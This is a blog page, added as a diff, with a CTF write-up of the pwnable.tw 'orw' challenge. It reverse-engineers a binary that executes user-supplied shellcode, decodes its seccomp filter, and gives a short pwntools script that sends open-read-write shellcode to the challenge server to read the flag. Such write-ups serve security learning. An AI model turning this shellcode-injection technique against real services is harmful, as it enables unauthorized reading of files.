@@ -1,0 +1,241 @@
+<!DOCTYPE html><html lang="en" data-theme="dark"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"><title>pwnable.tw — orw | Just a Blog by Sharkkcode ... 紀錄，也是一種享受生活的方式 XD</title><meta name="keywords" content="CTF,PWN"><meta name="author" content="Sharkkcode"><meta name="copyright" content="Sharkkcode"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#0d0d0d"><meta name="description" content="pwnable.tw — orw Challenge https:&#x2F;&#x2F;pwnable.tw&#x2F;challenge&#x2F;#2 orw [100 pts] Read the flag from &#x2F;home&#x2F;orw&#x2F;flag. Only open read write syscall are allowed to use. nc chall.pwnable.tw 10001 https:&#x2F;&#x2F;pwnable.t">
+<meta property="og:type" content="article">
+<meta property="og:title" content="pwnable.tw — orw">
+<meta property="og:url" content="https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-orw/index.html">
+<meta property="og:site_name" content="Just a Blog by Sharkkcode ... 紀錄，也是一種享受生活的方式 XD">
+<meta property="og:description" content="pwnable.tw — orw Challenge https:&#x2F;&#x2F;pwnable.tw&#x2F;challenge&#x2F;#2 orw [100 pts] Read the flag from &#x2F;home&#x2F;orw&#x2F;flag. Only open read write syscall are allowed to use. nc chall.pwnable.tw 10001 https:&#x2F;&#x2F;pwnable.t">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://sharkkcode.github.io/img/wall.jpg">
+<meta property="article:published_time" content="2026-12-11T03:39:03.000Z">
+<meta property="article:modified_time" content="2026-12-11T03:39:40.971Z">
+<meta property="article:author" content="Sharkkcode">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="PWN">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://sharkkcode.github.io/img/wall.jpg"><link rel="shortcut icon" href="/img/fishingcat.jpg"><link rel="canonical" href="https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-orw/"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free/css/all.min.css" media="print" onload="this.media='all'"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/ui/dist/fancybox.min.css" media="print" onload="this.media='all'"><script>const GLOBAL_CONFIG = { 
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  noticeOutdate: undefined,
+  highlight: {"plugin":"highlighjs","highlightCopy":true,"highlightLang":false,"highlightHeightLimit":false},
+  copy: {
+    success: 'Copy successfully',
+    error: 'Copy error',
+    noSupport: 'The browser does not support'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: 'days',
+  date_suffix: {
+    just: 'Just',
+    min: 'minutes ago',
+    hour: 'hours ago',
+    day: 'days ago',
+    month: 'months ago'
+  },
+  copyright: undefined,
+  lightbox: 'fancybox',
+  Snackbar: undefined,
+  source: {
+    justifiedGallery: {
+      js: 'https://cdn.jsdelivr.net/npm/flickr-justified-gallery/dist/fjGallery.min.js',
+      css: 'https://cdn.jsdelivr.net/npm/flickr-justified-gallery/dist/fjGallery.min.css'
+    }
+  },
+  isPhotoFigcaption: false,
+  islazyload: false,
+  isAnchor: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'pwnable.tw — orw',
+  isPost: true,
+  isHome: false,
+  isHighlightShrink: false,
+  isToc: true,
+  postUpdate: '2026-12-11 11:39:40'
+}</script><noscript><style type="text/css">
+  #nav {
+    opacity: 1
+  }
+  .justified-gallery img {
+    opacity: 1
+  }
+
+  #recent-posts time,
+  #post-meta time {
+    display: inline !important
+  }
+</style></noscript><script>(win=>{
+    win.saveToLocal = {
+      set: function setWithExpiry(key, value, ttl) {
+        if (ttl === 0) return
+        const now = new Date()
+        const expiryDay = ttl * 86400000
+        const item = {
+          value: value,
+          expiry: now.getTime() + expiryDay,
+        }
+        localStorage.setItem(key, JSON.stringify(item))
+      },
+
+      get: function getWithExpiry(key) {
+        const itemStr = localStorage.getItem(key)
+
+        if (!itemStr) {
+          return undefined
+        }
+        const item = JSON.parse(itemStr)
+        const now = new Date()
+
+        if (now.getTime() > item.expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return item.value
+      }
+    }
+  
+    win.getScript = url => new Promise((resolve, reject) => {
+      const script = document.createElement('script')
+      script.src = url
+      script.async = true
+      script.onerror = reject
+      script.onload = script.onreadystatechange = function() {
+        const loadState = this.readyState
+        if (loadState && loadState !== 'loaded' && loadState !== 'complete') return
+        script.onload = script.onreadystatechange = null
+        resolve()
+      }
+      document.head.appendChild(script)
+    })
+  
+      win.activateDarkMode = function () {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      win.activateLightMode = function () {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+      const t = saveToLocal.get('theme')
+    
+          if (t === 'dark') activateDarkMode()
+          else if (t === 'light') activateLightMode()
+        
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        if (asideStatus === 'hide') {
+          document.documentElement.classList.add('hide-aside')
+        } else {
+          document.documentElement.classList.remove('hide-aside')
+        }
+      }
+    
+    const detectApple = () => {
+      if(/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)){
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+    })(window)</script><script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-2445008510937449" crossorigin="anonymous"></script><link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Source+Serif+4:wght@400;600;700&family=Noto+Sans+TC:wght@400;500;700&family=JetBrains+Mono:wght@400;700&display=swap"><link rel="stylesheet" href="/css/custom.css"><meta name="generator" content="Hexo 6.2.0"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img is-center"><img src="/img/fishingcat.jpg" onerror="onerror=null;src='/img/friend_404.gif'" alt="avatar"/></div><div class="sidebar-site-data site-data is-center"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">50</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">20</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">5</div></a></div><hr/><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><span> Archives</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/07/08/About-Sharkkcode/"><span> About</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/09/14/Portfolio/"><span> Portfolio</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><span> Tags</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><span> Categories</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url('/img/wall.jpg')"><nav id="nav"><span id="blog_name"><a id="site-name" href="/">Just a Blog by Sharkkcode ... 紀錄，也是一種享受生活的方式 XD</a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><span> Home</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><span> Archives</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/07/08/About-Sharkkcode/"><span> About</span></a></div><div class="menus_item"><a class="site-page" href="https://sharkkcode.github.io/2022/09/14/Portfolio/"><span> Portfolio</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><span> Tags</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><span> Categories</span></a></div></div><div id="toggle-menu"><a class="site-page"><i class="fas fa-bars fa-fw"></i></a></div></div></nav><div id="post-info"><h1 class="post-title">pwnable.tw — orw</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">Created</span><time class="post-meta-date-created" datetime="2026-12-11T03:39:03.000Z" title="Created 2026-12-11 11:39:03">2026-12-11</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">Updated</span><time class="post-meta-date-updated" datetime="2026-12-11T03:39:40.971Z" title="Updated 2026-12-11 11:39:40">2026-12-11</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title="pwnable.tw — orw"><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">Post View:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="post-content" id="article-container"><h1 id="pwnable.tw-orw">pwnable.tw — orw</h1>
+<h2 id="challenge">Challenge</h2>
+<p>https://pwnable.tw/challenge/#2<br />
+orw [100 pts]<br />
+Read the flag from <code>/home/orw/flag</code>.<br />
+Only <code>open</code> <code>read</code> <code>write</code> syscall are allowed to use.<br />
+<code>nc chall.pwnable.tw 10001</code><br />
+https://pwnable.tw/static/chall/orw</p>
+<h3 id="basic-observations">Basic observations</h3>
+<p>Running <code>file</code> and <code>pwn checksec</code>, I can see the binary is a 32-bit i386 ELF and isn't stripped. It's compiled without PIE, but has a stack canary and Partial RELRO.</p>
+<h2 id="reverse-engineering">Reverse engineering</h2>
+<h3 id="main"><code>main</code></h3>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">undefined4 <span class="title function_">main</span><span class="params">(<span class="type">void</span>)</span> &#123;</span><br><span class="line">  orw_seccomp();</span><br><span class="line">  <span class="built_in">printf</span>(<span class="string">&quot;Give my your shellcode:&quot;</span>);</span><br><span class="line">  read(<span class="number">0</span>,shellcode,<span class="number">200</span>);</span><br><span class="line">  (*(code *)shellcode)();</span><br><span class="line">  <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>main</code> reads my input into <code>shellcode</code> and then calls it as a function. Checking the symbol table with <code>objdump -t</code> shows that <code>shellcode</code> is a 200-byte buffer in <code>.bss</code>. So I can send shellcode directly and the program will run it. 🎯</p>
+<h3 id="orw_seccomp"><code>orw_seccomp</code></h3>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">void</span> <span class="title function_">orw_seccomp</span><span class="params">(<span class="type">void</span>)</span> &#123;</span><br><span class="line">  <span class="comment">// ...</span></span><br><span class="line">  prctl(PR_SET_SECCOMP,SECCOMP_MODE_FILTER,&amp;prog);</span><br><span class="line">  <span class="comment">// ...</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>orw_seccomp</code> copies the filter stored at <code>seccomp_filter</code> onto the stack, then installs it with <code>prctl</code>. From then on, every syscall the process makes is checked against that filter.</p>
+<h3 id="seccomp_filter"><code>seccomp_filter</code></h3>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">code   jt  jf  k</span><br><span class="line">20 00  00  00  04 00 00 00   A = arch</span><br><span class="line">15 00  00  09  03 00 00 40   if (A != ARCH_I386) goto ALLOW</span><br><span class="line">20 00  00  00  00 00 00 00   A = sys_number</span><br><span class="line">15 00  07  00  ad 00 00 00   if (A == rt_sigreturn) goto ALLOW</span><br><span class="line">15 00  06  00  77 00 00 00   if (A == sigreturn) goto ALLOW</span><br><span class="line">15 00  05  00  fc 00 00 00   if (A == exit_group) goto ALLOW</span><br><span class="line">15 00  04  00  01 00 00 00   if (A == exit) goto ALLOW</span><br><span class="line">15 00  03  00  05 00 00 00   if (A == open) goto ALLOW</span><br><span class="line">15 00  02  00  03 00 00 00   if (A == read) goto ALLOW</span><br><span class="line">15 00  01  00  04 00 00 00   if (A == write) goto ALLOW</span><br><span class="line">06 00  00  00  26 00 05 00   return ERRNO(38)  /* ENOSYS */</span><br><span class="line">06 00  00  00  00 00 ff 7f   return ALLOW</span><br></pre></td></tr></table></figure>
+<p>The left column is the raw filter, a small program in BPF bytecode that the kernel runs on every syscall the process makes. The right column is the decoded pseudo code. Each row is one BPF instruction, stored as a <code>struct sock_filter</code>: <code>code</code> (2 bytes), <code>jt</code>, <code>jf</code> (1 byte each) and <code>k</code> (4 bytes), all little-endian. The instructions work on <code>A</code>, BPF's accumulator register. <code>A</code> is not a field in the bytes; the type of instruction implies it.</p>
+<p>Only three <code>code</code> values appear in this filter. <code>0x20</code> is a load: it puts the 32-bit value at offset <code>k</code> of <code>struct seccomp_data</code> into <code>A</code>, where offset <code>0</code> is the syscall number and <code>4</code> is the architecture. <code>0x15</code> is a conditional jump: if <code>A</code> equals <code>k</code>, it skips <code>jt</code> instructions, otherwise <code>jf</code>, counting from the next instruction, so a 0 simply falls through. <code>0x06</code> returns <code>k</code> as the action: <code>0x7fff0000</code> means ALLOW, and <code>0x00050026</code> means ERRNO with errno <code>0x26</code> (38, <code>ENOSYS</code>).</p>
+<p>Only 7 syscalls are allowed: <code>open</code>, <code>read</code>, <code>write</code>, <code>exit</code>, <code>exit_group</code>, <code>sigreturn</code>, and <code>rt_sigreturn</code>. Every other syscall fails with <code>ENOSYS</code>. 🔒</p>
+<h2 id="exploit">Exploit</h2>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">context.arch = <span class="string">&#x27;i386&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># cat2 emits only open + read + write, all 3 allowed by the filter</span></span><br><span class="line">sc = asm(shellcraft.i386.linux.cat2(<span class="string">&#x27;/home/orw/flag&#x27;</span>)</span><br><span class="line">       + shellcraft.i386.linux.exit(<span class="number">0</span>))</span><br><span class="line"></span><br><span class="line">p = remote(<span class="string">&#x27;chall.pwnable.tw&#x27;</span>, <span class="number">10001</span>)</span><br><span class="line">p.recvuntil(<span class="string">b&#x27;shellcode:&#x27;</span>)</span><br><span class="line">p.send(sc)</span><br><span class="line"><span class="built_in">print</span>(p.recvall(timeout=<span class="number">5</span>))</span><br></pre></td></tr></table></figure>
+<h2 id="wrap-up">Wrap-up</h2>
+<p>The program reads 200 bytes into a fixed address and calls it directly, so arbitrary shellcode runs without any memory corruption. The real constraint is the seccomp filter that <code>orw_seccomp</code> installs. It allows only 7 syscalls, including <code>open</code>, <code>read</code>, and <code>write</code>, so a shell is out of reach and all I can do is read the file and print it. Generating <code>open</code>/<code>read</code>/<code>write</code> shellcode with pwntools' <code>shellcraft.cat2</code> and sending it in is enough to get the flag.</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta">Author: </span><span class="post-copyright-info"><a href="https://sharkkcode.github.io">Sharkkcode</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta">Link: </span><span class="post-copyright-info"><a href="https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-orw/">https://sharkkcode.github.io/2026/12/11/pwnable-tw-%E2%80%94-orw/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta">Copyright Notice: </span><span class="post-copyright-info">All articles in this blog are licensed under <a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">CC BY-NC-SA 4.0</a> unless stating additionally.</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/PWN/">PWN</a></div><div class="post_share"></div></div><nav class="pagination-post" id="pagination"><div class="prev-post pull-left"><a href="/2026/12/11/pwnable-tw-%E2%80%94-calc/"><img class="prev-cover" src="/img/wall.jpg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post"><div class="pagination-info"><div class="label">Previous Post</div><div class="prev_info">pwnable.tw — calc</div></div></a></div><div class="next-post pull-right"><a href="/2026/11/05/%E8%B1%86%E8%8E%8A/"><img class="next-cover" src="/img/wall.jpg" onerror="onerror=null;src='/img/404.jpg'" alt="cover of next post"><div class="pagination-info"><div class="label">Next Post</div><div class="next_info">豆莊</div></div></a></div></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>Related Articles</span></div><div class="relatedPosts-list"><div><a href="/2022/07/23/pwnable-tw-start/" title="pwnable tw start"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2022-07-23</div><div class="title">pwnable tw start</div></div></a></div><div><a href="/2026/12/11/pwnable-tw-%E2%80%94-calc/" title="pwnable.tw — calc"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-11</div><div class="title">pwnable.tw — calc</div></div></a></div><div><a href="/2023/02/08/2019-Trendmicro-CTF-Wildcard-400/" title="2019 Trendmicro CTF Wildcard 400"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2023-02-08</div><div class="title">2019 Trendmicro CTF Wildcard 400</div></div></a></div><div><a href="/2022/07/21/CTF-Introduction/" title="CTF Introduction"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2022-07-21</div><div class="title">CTF Introduction</div></div></a></div><div><a href="/2022/08/16/SHELL-CTF-2022/" title="SHELL CTF 2022"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2022-08-16</div><div class="title">SHELL CTF 2022</div></div></a></div><div><a href="/2024/09/13/CSAW-CTF-Qualification-Round-2024-Writeups/" title="CSAW CTF Qualification Round 2024 Writeups"><img class="cover" src="/img/wall.jpg" alt="cover"><div class="content is-center"><div class="date"><i class="far fa-calendar-alt fa-fw"></i> 2024-09-13</div><div class="title">CSAW CTF Qualification Round 2024 Writeups</div></div></a></div></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info"><div class="is-center"><div class="avatar-img"><img src="/img/fishingcat.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info__name">Sharkkcode</div><div class="author-info__description">Keep Learning</div></div><div class="card-info-data site-data is-center"><a href="/archives/"><div class="headline">Articles</div><div class="length-num">50</div></a><a href="/tags/"><div class="headline">Tags</div><div class="length-num">20</div></a><a href="/categories/"><div class="headline">Categories</div><div class="length-num">5</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/Sharkkcode"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>Announcement</span></div><div class="announcement_content">This is my BLOG ~~~</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>Catalog</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#pwnable.tw-orw"><span class="toc-number">1.</span> <span class="toc-text">pwnable.tw — orw</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#challenge"><span class="toc-number">1.1.</span> <span class="toc-text">Challenge</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#basic-observations"><span class="toc-number">1.1.1.</span> <span class="toc-text">Basic observations</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#reverse-engineering"><span class="toc-number">1.2.</span> <span class="toc-text">Reverse engineering</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#main"><span class="toc-number">1.2.1.</span> <span class="toc-text">main</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#orw_seccomp"><span class="toc-number">1.2.2.</span> <span class="toc-text">orw_seccomp</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#seccomp_filter"><span class="toc-number">1.2.3.</span> <span class="toc-text">seccomp_filter</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#exploit"><span class="toc-number">1.3.</span> <span class="toc-text">Exploit</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#wrap-up"><span class="toc-number">1.4.</span> <span class="toc-text">Wrap-up</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>Recent Post</span></div><div class="aside-list"><div class="aside-list-item"><a class="thumbnail" href="/2026/12/11/pwnable-tw-%E2%80%94-calc/" title="pwnable.tw — calc"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="pwnable.tw — calc"/></a><div class="content"><a class="title" href="/2026/12/11/pwnable-tw-%E2%80%94-calc/" title="pwnable.tw — calc">pwnable.tw — calc</a><time datetime="2026-12-11T03:43:28.000Z" title="Created 2026-12-11 11:43:28">2026-12-11</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/12/11/pwnable-tw-%E2%80%94-orw/" title="pwnable.tw — orw"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="pwnable.tw — orw"/></a><div class="content"><a class="title" href="/2026/12/11/pwnable-tw-%E2%80%94-orw/" title="pwnable.tw — orw">pwnable.tw — orw</a><time datetime="2026-12-11T03:39:03.000Z" title="Created 2026-12-11 11:39:03">2026-12-11</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/11/05/%E8%B1%86%E8%8E%8A/" title="豆莊"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="豆莊"/></a><div class="content"><a class="title" href="/2026/11/05/%E8%B1%86%E8%8E%8A/" title="豆莊">豆莊</a><time datetime="2026-11-05T08:02:28.000Z" title="Created 2026-11-05 16:02:28">2026-11-05</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/25/%E7%94%A8%E6%9C%89%E9%99%90%E7%8B%80%E6%85%8B%E6%A9%9F%E8%A7%A3-LeetCode-65-Valid-Number/" title="用有限狀態機解 LeetCode 65 Valid Number"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="用有限狀態機解 LeetCode 65 Valid Number"/></a><div class="content"><a class="title" href="/2026/10/25/%E7%94%A8%E6%9C%89%E9%99%90%E7%8B%80%E6%85%8B%E6%A9%9F%E8%A7%A3-LeetCode-65-Valid-Number/" title="用有限狀態機解 LeetCode 65 Valid Number">用有限狀態機解 LeetCode 65 Valid Number</a><time datetime="2026-10-25T06:42:38.000Z" title="Created 2026-10-25 14:42:38">2026-10-25</time></div></div><div class="aside-list-item"><a class="thumbnail" href="/2026/10/22/HTB-Titanic/" title="HTB Titanic"><img src="/img/wall.jpg" onerror="this.onerror=null;this.src='/img/404.jpg'" alt="HTB Titanic"/></a><div class="content"><a class="title" href="/2026/10/22/HTB-Titanic/" title="HTB Titanic">HTB Titanic</a><time datetime="2026-10-22T14:15:34.000Z" title="Created 2026-10-22 22:15:34">2026-10-22</time></div></div></div></div></div></div></main><footer id="footer"><div id="footer-wrap"><div class="copyright">&copy;2020 - 2026 By Sharkkcode</div><div class="framework-info"><span>Framework </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo</a><span class="footer-separator">|</span><span>Theme </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly</a></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="Read Mode"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="Switch Between Light And Dark Mode"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="Toggle between single-column and double-column"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside_config" type="button" title="Setting"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="Table Of Contents"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="Back To Top"><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js"></script><script src="/js/main.js"></script><script src="https://cdn.jsdelivr.net/npm/@fancyapps/ui/dist/fancybox.umd.min.js"></script><div class="js-pjax"><script>if (!window.MathJax) {
+  window.MathJax = {
+    tex: {
+      inlineMath: [ ['$','$'], ["\\(","\\)"]],
+      tags: 'ams'
+    },
+    chtml: {
+      scale: 1.2
+    },
+    options: {
+      renderActions: {
+        findScript: [10, doc => {
+          for (const node of document.querySelectorAll('script[type^="math/tex"]')) {
+            const display = !!node.type.match(/; *mode=display/)
+            const math = new doc.options.MathItem(node.textContent, doc.inputJax[0], display)
+            const text = document.createTextNode('')
+            node.parentNode.replaceChild(text, node)
+            math.start = {node: text, delim: '', n: 0}
+            math.end = {node: text, delim: '', n: 0}
+            doc.math.push(math)
+          }
+        }, ''],
+        insertScript: [200, () => {
+          document.querySelectorAll('mjx-container:not\([display]\)').forEach(node => {
+            const target = node.parentNode
+            if (target.nodeName.toLowerCase() === 'li') {
+              target.parentNode.classList.add('has-jax')
+            } else {
+              target.classList.add('has-jax')
+            }
+          });
+        }, '', false]
+      }
+    }
+  }
+  
+  const script = document.createElement('script')
+  script.src = 'https://cdn.jsdelivr.net/npm/mathjax/es5/tex-mml-chtml.min.js'
+  script.id = 'MathJax-script'
+  script.async = true
+  document.head.appendChild(script)
+} else {
+  MathJax.startup.document.state(0)
+  MathJax.texReset()
+  MathJax.typeset()
+}</script><script>(() => {
+  const $mermaidWrap = document.querySelectorAll('#article-container .mermaid-wrap')
+  if ($mermaidWrap.length) {
+    window.runMermaid = () => {
+      window.loadMermaid = true
+      const theme = document.documentElement.getAttribute('data-theme') === 'dark' ? 'dark' : 'default'
+
+      Array.from($mermaidWrap).forEach((item, index) => {
+        const mermaidSrc = item.firstElementChild
+        const mermaidThemeConfig = '%%{init:{ \'theme\':\'' + theme + '\'}}%%\n'
+        const mermaidID = 'mermaid-' + index
+        const mermaidDefinition = mermaidThemeConfig + mermaidSrc.textContent
+        mermaid.mermaidAPI.render(mermaidID, mermaidDefinition, (svgCode) => {
+          mermaidSrc.insertAdjacentHTML('afterend', svgCode)
+        })
+      })
+    }
+
+    const loadMermaid = () => {
+      window.loadMermaid ? runMermaid() : getScript('https://cdn.jsdelivr.net/npm/mermaid/dist/mermaid.min.js').then(runMermaid)
+    }
+
+    window.pjax ? loadMermaid() : document.addEventListener('DOMContentLoaded', loadMermaid)
+  }
+})()</script></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script></div></body></html>
